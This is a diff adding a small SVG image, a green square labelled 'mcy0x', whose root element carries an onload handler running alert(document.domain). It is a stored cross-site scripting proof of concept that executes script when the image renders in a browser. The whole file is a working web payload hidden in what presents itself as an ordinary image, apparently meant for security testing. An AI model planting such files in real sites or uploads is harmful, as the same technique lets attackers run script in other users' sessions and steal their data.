@@ -1,0 +1,5 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<svg xmlns="http://www.w3.org/2000/svg" onload="alert(document.domain)" width="100" height="100">
+  <rect width="100" height="100" fill="green"/>
+  <text x="10" y="55" fill="white">mcy0x</text>
+</svg>
